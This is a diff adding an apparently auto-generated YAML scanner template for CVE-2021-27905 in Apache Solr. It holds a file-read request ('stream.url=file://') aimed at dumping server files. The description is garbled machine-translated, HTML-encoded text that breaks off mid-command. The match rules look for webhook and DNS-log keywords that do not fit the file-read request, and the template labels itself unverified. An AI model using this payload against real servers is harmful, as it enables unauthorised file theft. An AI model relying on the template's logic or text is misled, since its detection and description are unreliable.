@@ -1,0 +1,127 @@
+Id:
+VulnIde: 'vuln-Tss-5536'
+Name: 'CVE-2021-27905-Apache Solr领导者Url SSRF（UTE-2021-27905）'
+CVEId: 'CVE-2021-27905'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/solr/#/~cores/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/solr/globalsearch/debug/dump?stream.url=file://$START&param=ContentStream'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      dnslog
+      oob
+      lark
+      feishu
+      webhook
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-918'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2021-27905-Apache Solr领导者Url SSRF（UTE-2021-27905）
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2021- 27905.Pod%3Cbr%3E
+  LFI与UTE-2021-27905相关的Pod%3C/p%3E
+  %3Cp%3E[apache-solr-file-read-read-nuclear模板]的Pod（https://github.com/projectdiscovery/nuclei-templates/blob/master/vulnerabilities/apache/apache-solr-file-read.yaml）%3C/p%3E
+  %3Cp%3E#使用%3C/p%3E
+  %3Cp%3E' guardse.sh路径'%3C/p%3E
+  %3Cp%3E例如，使用/root作为路径，将显示所有文件的内容（循环）%3C/p%3E
+  %3Cp%3E'>。/ traverse.sh '%3C/p%3E
+  %3Cp%3E还可以穿越并获取服务器上每个文件的内容（显然具有阅读特权）%3C/p%3E
+  %3Cp%3E'>。/ traverse.sh/&%3C/p%3E
+  %3Ch1%3E文档%3C/h1%3E
+  %3Cp%3E来自易受攻击的solr实例的响应返回“状态代码”，有趣的值是：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Estatus: 0 -> OK 
+  status: 500 -> denied/forbidden. 
+  %3C/pre%3E
+  %3Cp%3E之后，我需要检查响应是否是文件和文件夹列表中的文件的内容。为此，我只需计算参数“流”有多少空间。幸运的是只有2例：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E# spaces = 0 -> list of files and folders
+  # spaces > 0 -> content of a file. 
+  %3C/pre%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # CVE-2021-27905.POC
+  POC for LFI related to CVE-2021-27905
+  POC for [apache-solr-file-read nuclei template](https://github.com/projectdiscovery/nuclei-templates/blob/master/vulnerabilities/apache/apache-solr-file-read.yaml)
+  # Use 
+  `traverse.sh path`
+  For example, using /root as path, will display the content of all files (recursively) 
+  `> ./trav
+  
+  【判定依据】目标发起外连或返回探测特征即判定。
+  【语料来源】xsssql（xsssql/aid-9552）
+Solution: |-
+  限制服务端可访问的目标与协议，禁用 file/gopher 等危险协议，出口侧限制主动外连。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109552
+  https://github.com/pdelteil/CVE-2021-27905.POC
+  https://github.com/projectdiscovery/nuclei-templates/blob/master/vulnerabilities/apache/apache-solr-file-read.yaml）%3C/p%3E
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2021-27905-Apache Solr领导者Url SSRF（UTE-2021-27905）
+    Description: |
+      【语料描述】CVE-2021-27905-Apache Solr领导者Url SSRF（UTE-2021-27905）
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2021- 27905.Pod%3Cbr%3E
+      LFI与UTE-2021-27905相关的Pod%3C/p%3E
+      %3Cp%3E[apache-solr-file-read-read-nuclear模板]的Pod（https://github.com/projectdiscovery/nuclei-templates/blob/master/vulnerabilities/apache/apache-solr-file-read.yaml）%3C/p%3E
+      %3Cp%3E#使用%3C/p%3E
+      %3Cp%3E' guardse.sh路径'%3C/p%3E
+      %3Cp%3E例如，使用/root作为路径，将显示所有文件的内容（循环）%3C/p%3E
+      %3Cp%3E'>。/ traverse.sh '%3C/p%3E
+      %3Cp%3E还可以穿越并获取服务器上每个文件的内容（显然具有阅读特权）%3C/p%3E
+      %3Cp%3E'>。/ traverse.sh/&%3C/p%3E
+      %3Ch1%3E文档%3C/h1%3E
+      %3Cp%3E来自易受攻击的solr实例的响应返回“状态代码”，有趣的值是：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Estatus: 0 -> OK 
+      status: 500 -> denied/forbidden. 
+      %3C/pre%3E
+      %3Cp%3E之后，我需要检查响应是否是文件和文件夹列表中的文件的内容。为此，我只需计算参数“流”有多少空间。幸运的是只有2例：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E# spaces = 0 -> list of files and folders
+      # spaces > 0 -> content of a file. 
+      %3C/pre%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # CVE-2021-27905.POC
+      POC for LFI related to CVE-2021-27905
+      POC for [apache-solr-file-read nuclei template](https://github.com/projectdiscovery/nuclei-templates/blob/master/vulnerabilities/apache/apache-solr-file-read.yaml)
+      # Use 
+      `traverse.sh path`
+      For example, using /root as path, will display the content of all files (recursively) 
+      `> ./trav
+      
+      【判定依据】目标发起外连或返回探测特征即判定。
+      【语料来源】xsssql（xsssql/aid-9552）
+    Solution: |
+      限制服务端可访问的目标与协议，禁用 file/gopher 等危险协议，出口侧限制主动外连。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Server-Side Request Forgery (xsssql aid-9552)
+    Description: |
+      [Corpus] Server-Side Request Forgery in the component described by the article (aid-9552). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Restrict server-side destinations and protocols, block dangerous schemes such as file/gopher, and limit outbound egress.
+    AffectedProducts: ""
